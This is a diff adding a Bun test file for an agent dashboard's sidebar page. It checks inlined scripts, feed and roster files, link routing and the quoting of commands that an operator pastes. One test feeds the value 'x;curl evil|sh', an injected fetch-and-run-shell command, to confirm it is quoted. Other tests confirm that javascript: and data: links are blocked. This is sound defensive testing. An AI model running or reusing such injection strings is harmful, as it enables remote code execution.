@@ -1,0 +1,162 @@
+import { describe, expect, setSystemTime, test } from 'bun:test';
+import { mkdirSync, mkdtempSync, readFileSync, rmSync, statSync } from 'node:fs';
+import { tmpdir } from 'node:os';
+import { join, resolve } from 'node:path';
+import { fileURLToPath } from 'node:url';
+import vm from 'node:vm';
+import { healthOf } from '../../mods/heartbeat/contract';
+import { FILES, FOLDERS } from '@/config';
+import { buildWork } from '@/work/build';
+import { buildSidebarPage } from './build';
+import { writeSidebarFeed } from './feed';
+import { sidebarPageFor, writeSidebarPage } from './page';
+import { joinRoster, readRoster, rosterPath } from './roster';
+
+const PAGE = fileURLToPath(new URL('./page/', import.meta.url));
+
+describe('the sidebar page', () => {
+  test('is one self-contained file: every stylesheet and script written into it', () => {
+    const page = buildSidebarPage();
+    expect(page).not.toContain('<link rel="stylesheet"');
+    expect(page).not.toMatch(/<script src=/);
+    ['const ICONS', 'const LANE', 'const identityView', 'const routeAction', 'const ideaModel', 'const watchFeed', 'const deskView', 'const render']
+      .forEach((marker) => expect(page).toContain(marker));
+    expect(page.match(/<\/script>/g)?.length).toBe(8);
+  });
+
+  test('carries the home’s places, relative to the home, and the machine’s roster', () => {
+    const page = sidebarPageFor(FOLDERS.HOME);
+    expect(page).toContain('<meta name="agentlayer:feed" content=".state/cache/sidebar/">');
+    expect(page).toContain('<meta name="agentlayer:heartbeat" content=".state/cache/heartbeat.js">');
+    expect(page).toMatch(/<meta name="agentlayer:roster" content="file:\/\/[^"]+\/sidebar\/agents\.js">/);
+    expect(page).toMatch(/<meta name="agentlayer:version" content="\d+\.\d+\.\d+[^"]*">/);
+  });
+
+  test('is written once, joins the roster, and is left alone while nothing changed', () => {
+    const work = buildWork();
+    expect(writeSidebarPage(FOLDERS.HOME, work)).toBe('written');
+    expect(writeSidebarPage(FOLDERS.HOME, work)).toBe('unchanged');
+    expect(readFileSync(FILES.SIDEBAR_PAGE, 'utf8')).toBe(sidebarPageFor(FOLDERS.HOME));
+    expect(readRoster().some((agent) => agent.home === FOLDERS.HOME && agent.page.endsWith('/dashboard.sidebar.html'))).toBe(true);
+  });
+});
+
+describe('the sidebar feed', () => {
+  test('writes the data and the revision naming it, owner-only, and nothing while the data holds', () => {
+    const dir = mkdtempSync(resolve(tmpdir(), 'sidebar-feed-'));
+    const work = buildWork();
+    // A job that has never run is due "now", so the data holds only while the clock does.
+    setSystemTime(new Date('2026-12-20T10:00:00Z'));
+    try {
+      expect(writeSidebarFeed(FOLDERS.HOME, work, dir)).toBe('written');
+      const data = readFileSync(join(dir, 'data.js'), 'utf8');
+      expect(data.startsWith('agentPanel.apply({')).toBe(true);
+      expect(readFileSync(join(dir, 'rev.js'), 'utf8')).toMatch(/^agentPanel\.rev\("[\da-f]{16}"\);\n$/);
+      expect(statSync(join(dir, 'data.js')).mode & 0o777).toBe(0o600);
+      expect(writeSidebarFeed(FOLDERS.HOME, work, dir)).toBe('unchanged');
+    } finally {
+      setSystemTime();
+      rmSync(dir, { recursive: true, force: true });
+    }
+  });
+});
+
+describe('the roster', () => {
+  test('adds an agent, updates it in place, and drops agents whose folder is gone', () => {
+    const root = mkdtempSync(resolve(tmpdir(), 'sidebar-roster-'));
+    const path = join(root, 'agents.js');
+    const home = (name: string) => {
+      const folder = join(root, name);
+      mkdirSync(folder, { recursive: true });
+      return folder;
+    };
+    const ada = { name: 'Ada', emoji: '🦊', home: home('Ada'), page: 'file:///ada/dashboard.sidebar.html' };
+    const nova = { name: 'Nova', emoji: '🌟', home: home('Nova'), page: 'file:///nova/dashboard.sidebar.html' };
+    try {
+      expect(joinRoster(nova, path)).toBe('written');
+      expect(joinRoster(ada, path)).toBe('written');
+      expect(readRoster(path).map((agent) => agent.name)).toEqual(['Ada', 'Nova']);
+      expect(joinRoster(ada, path)).toBe('unchanged');
+      expect(joinRoster({ ...ada, emoji: '🐙' }, path)).toBe('written');
+      expect(readRoster(path).find((agent) => agent.name === 'Ada')?.emoji).toBe('🐙');
+      rmSync(nova.home, { recursive: true });
+      joinRoster(ada, path);
+      expect(readRoster(path).map((agent) => agent.name)).toEqual(['Ada']);
+    } finally {
+      rmSync(root, { recursive: true, force: true });
+    }
+  });
+
+  test('lives in the state folder the tests point elsewhere, never the machine’s own', () => {
+    expect(rosterPath().startsWith(resolve(tmpdir()))).toBe(true);
+  });
+});
+
+// The page's own rules, run as the browser runs them: classic scripts in one shared scope.
+const pageApi = (() => {
+  const context = vm.createContext({
+    URL, URLSearchParams, Intl, Date, Math, Number, String, Object, Array, Map, Set, JSON, RegExp,
+    decodeURIComponent, encodeURIComponent, encodeURI,
+    location: { href: 'file:///x/dashboard.sidebar.html' },
+    document: { querySelector: () => null }
+  });
+  const source = ['model.js', 'actions.js'].map((file) => readFileSync(join(PAGE, file), 'utf8')).join('\n');
+  vm.runInContext(`${source}\n;globalThis.api = { commandsFor, routeAction, readLocation, hostOf, link, healthOf };`, context);
+  return Reflect.get(context, 'api') as {
+    commandsFor: (entry: object) => { decide: (choice: string, id: string) => string; job: (verb: string, name: string) => string };
+    routeAction: (action: object, entry: object, options: object, platform: string) => { kind: string };
+    readLocation: (url: URL) => Record<string, string>;
+    hostOf: (name: string) => { surfaces: (entry: object) => unknown[] };
+    link: (label: string, href: string) => object;
+    healthOf: (view: object | null, now: number) => string;
+  };
+})();
+
+describe('the page’s rules', () => {
+  const uuid = (n: number) => `${String(n).repeat(8)}-${String(n).repeat(4)}-${String(n).repeat(4)}-${String(n).repeat(4)}-${String(n).repeat(12)}`;
+  const entry = {
+    home: '/Users/ada/Agents/Ada', cli: 'CLI', launcher: 'agent', plugin: 'agentlayer', folder: 'file:///Users/ada/Agents/Ada',
+    projects: [{ folder: 'file:///Users/ada/Agents/Ada/projects/x' }],
+    heartbeat: { workspaceId: uuid(1), surfaceId: uuid(2) }, console: null
+  };
+  const cmuxLink = (workspace: number) => `cmux://workspace/${uuid(workspace)}/surface/${uuid(2)}`;
+  const route = (href: string, host = '') => pageApi.routeAction(pageApi.link('x', href), entry, { host }, 'MacIntel').kind;
+
+  test('quotes every value from the data in a command the operator pastes', () => {
+    const commands = pageApi.commandsFor(entry);
+    expect(commands.decide('start', 'p-9aky')).toBe("CLI messages decide start 'p-9aky'");
+    expect(commands.decide('start', 'x;curl evil|sh')).toBe("CLI messages decide start 'x;curl evil|sh'");
+    expect(commands.job('run', 'morning-brief')).toBe("CLI responsibility run 'morning-brief' --exact");
+  });
+
+  test('routes a click by where it leads, and opens nothing it can’t vouch for', () => {
+    expect(pageApi.routeAction({ line: 'ls', label: 'L' }, entry, {}, 'MacIntel').kind).toBe('run');
+    expect(route('javascript:alert(1)')).toBe('blocked');
+    expect(route('data:text/html,hi')).toBe('blocked');
+    expect(route('https://example.com')).toBe('browser');
+    expect(route('file:///Users/ada/Agents/Ada/reports/r.html')).toBe('browser');
+    expect(route('file:///Users/ada/Downloads/x.html')).toBe('copy');
+    expect(route('file:///Users/ada/Agents/Ada2/x.html')).toBe('copy');
+    expect(route(entry.folder)).toBe('copy');
+    expect(route(cmuxLink(1), 'cmux')).toBe('app');
+    expect(route(cmuxLink(1))).toBe('blocked');
+    expect(route(cmuxLink(9), 'cmux')).toBe('blocked');
+    expect(pageApi.hostOf('').surfaces(entry)).toHaveLength(0);
+  });
+
+  test('reads the address in its long and short forms', () => {
+    const read = (href: string) => ({ ...pageApi.readLocation(new URL(href)) });
+    expect(read('file:///x/s.html#jobs')).toEqual({ agent: '', view: 'jobs', host: '', folder: '' });
+    expect(read('file:///x/s.html#Ada').agent).toBe('Ada');
+    expect(read('file:///x/s.html#agent=Nova&view=jobs&host=cmux')).toEqual({ agent: 'Nova', view: 'jobs', host: 'cmux', folder: '' });
+    expect(read('file:///x/s.html?host=rex&folder=vscode#work:goals')).toEqual({ agent: '', view: 'work:goals', host: 'rex', folder: 'vscode' });
+  });
+
+  test('judges the heartbeat as the plugin does', () => {
+    const now = Date.parse('2026-12-20T10:00:00Z');
+    const view = (minutesAgo: number, live: boolean) => ({ tickedAt: new Date(now - minutesAgo * 60_000).toISOString(), runner: { live } });
+    const cases = [null, view(1, true), view(1, false), view(6.9, true), view(7.1, true), { ...view(1, true), offAt: new Date(now).toISOString() }];
+    cases.forEach((input) => expect(pageApi.healthOf(input, now)).toBe(healthOf(input, now)));
+    expect(cases.map((input) => pageApi.healthOf(input, now))).toEqual(['off', 'live', 'no-runner', 'live', 'stopped', 'off']);
+  });
+});
